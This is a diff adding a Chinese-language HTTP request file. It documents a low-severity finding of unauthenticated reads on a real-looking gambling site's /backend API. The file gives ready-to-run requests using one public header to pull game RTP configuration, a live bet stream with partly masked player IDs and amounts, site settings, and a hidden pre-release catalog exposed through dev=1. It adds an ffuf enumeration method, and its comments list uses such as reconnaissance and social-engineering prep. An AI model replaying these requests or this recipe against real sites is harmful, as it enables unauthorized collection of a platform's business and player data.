@@ -1,0 +1,107 @@
+# ============================================================
+# ubetasia.com /backend 多接口未授权读取（LuckOne 平台）
+# category: info-leak | severity: low | verified: 2026-11-04
+# ============================================================
+# 【前置条件】
+#   - 无需账号/Token/Cookie；仅需公开请求头 X-LuckOne-Audience: player
+#     （该头由前端 JS 硬编码，非秘密）。
+# 【判据逻辑】
+#   - 步骤0 证明 /backend 前缀默认要求 Bearer 鉴权（无凭据 401 missing_token）；
+#   - 步骤1-5 同一前缀下业务接口在同样零凭据条件下返回 200 + 业务数据
+#     => 未授权读取成立（鉴权基线与业务接口的对照）。
+#   - 步骤3a /backend/catalog 的 dev 开关同样零凭据可用：?dev=1 把未上线
+#     PREVIEW 游戏库整体放出（增量 221+ 条），无任何鉴权或环境限制。
+# 【失败常见原因】
+#   - 缺 X-LuckOne-Audience 头或值不对 -> 401/403；
+#   - 目标已加固/下线 -> 401/404；
+#   - 走了会改写头部的代理 -> 用 curl --noproxy '*' 直连。
+# 【复测环境】2026-11-04 16:10-16:35 macOS 本机 curl/ffuf 直连
+#   https://ubetasia.com，原始响应留存 data/tasks/25/i3141/
+#   (resp_*.json / games.json / catalog.json)。
+#   同日 finding_id=160 用当前构建重新对照复测 dev 开关（counts 78 vs 299），
+#   与首次发现一致。
+
+### 步骤0 基线：确认鉴权基线为 401
+GET /backend/auth/me HTTP/1.1
+Host: ubetasia.com
+X-LuckOne-Audience: player
+
+# 期望：HTTP/2 401
+# {"message":"missing_token","error":"Unauthorized","statusCode":401}
+
+### 步骤1 游戏配置未授权读取（泄露内部主键与 RTP 配置）
+GET /backend/games HTTP/1.1
+Host: ubetasia.com
+X-LuckOne-Audience: player
+
+# 期望：HTTP/2 200，64271 bytes，78 个游戏对象
+# 关键字段：brandId / apiLineId（内部主键）、providerCode（如 wxgame99）、
+#           defaultRtpBps（如 9600 = 96% RTP）、unlinkedWinEnabled=false
+# 用途：RTP/赔付规则分析、供应商与线路测绘、为后续打点找 game slug
+
+### 步骤2 单游戏详情（同前缀同判据）
+GET /backend/games/{slug} HTTP/1.1
+Host: ubetasia.com
+X-LuckOne-Audience: player
+
+# 期望：HTTP/2 200，返回该 slug 的游戏对象（结构同步骤1 的元素）
+
+### 步骤3 目录/分类接口
+GET /backend/catalog HTTP/1.1
+Host: ubetasia.com
+X-LuckOne-Audience: player
+
+# 期望：HTTP/2 200（catalog.json 已落盘）
+# 复测基线：200，64902 bytes，games=78（status 分布 LIVE 36 / PREVIEW 42）
+
+### 步骤3a dev 开关未鉴权：catalog?dev=1 放出未上线 PREVIEW 游戏库（增量面）
+GET /backend/catalog?dev=1 HTTP/2
+Host: ubetasia.com
+X-LuckOne-Audience: player
+（无 Authorization）
+
+# 期望：HTTP/2 200，213896 bytes，games=299（LIVE 36 / PREVIEW 263）
+#       —— 比默认基线多 221+ 条
+# 多出条目均为 status=PREVIEW 的未上线/预发布游戏，含：
+#   brandCode（供应商品牌，如 tada）、coverUrl=/dev-covers/*.webp（开发封面）、
+#   playersOnline（展示值）
+# => dev 开关未做任何鉴权或环境限制，等于把预发布游戏排期与
+#    供应商品牌情报暴露给任意访客。
+# 佐证：GET /dev-covers/3-bao-riches-by-tada.webp → 200 image/webp 匿名可读
+#       （目录列举 GET /dev-covers/ → 404，说明预览封面库真实存在）
+# 负面结论（别再翻）：对 214KB 响应全文 grep
+#   secret/key/token/password/internal/localhost/127.0.0.1/debug/admin
+#   均无新增命中 —— 不存在密钥、连接串、内网地址或调试开关，
+#   纯商业情报泄露，维持 low。
+# 失败常见原因：dev 参数换 0/true/on 等价性未验证；目标已加固则可能 403 或
+#   去掉 dev 分支；头缺失 → 401。
+
+### 步骤4 实时玩家投注流未授权读取（含部分脱敏的玩家标识与金额）
+GET /backend/live/snapshot HTTP/1.1
+Host: ubetasia.com
+X-LuckOne-Audience: player
+
+# 期望：HTTP/2 200，11147 bytes，bets[] 数组
+# 实测样例：
+# {"id":"9607165029280182365","gameId":"wxgame99-pg-74","player":"tk***d7",
+#  "stake":16.94,"profit":58.93,"currency":"USDT",
+#  "createdAt":"2026-11-04T08:11:12.805Z"}
+# 注意：player 为前端脱敏格式（tk***d7），金额/游戏/时间为明文
+
+### 步骤5 站点运营配置未授权读取
+GET /backend/site-settings HTTP/1.1
+Host: ubetasia.com
+X-LuckOne-Audience: player
+
+# 期望：HTTP/2 200，9911 bytes，关键字段：
+#   registration.open=true
+#   invite.template=https://{domain}/?invite={code}
+#   invite.domain=ubetasia.com
+#   lotteryDisplay.prizes.ranges（抽奖奖励区间）
+# 用途：业务规则分析、Invite 链接滥用面评估、社工前置情报
+
+### 枚举方法
+# 对 /backend/ 前缀用 ffuf 路径字典 + 固定头 X-LuckOne-Audience: player，
+# 以「401=有鉴权 / 200=未授权可读」二分出全部未保护接口。
+# 对返回列表型数据的接口记得追加常见调试/环境参数（dev=1/debug=1/preview=1）
+# 做二次对照，比较条数与字段差异 —— 本条 3a 就是这么挖出来的。
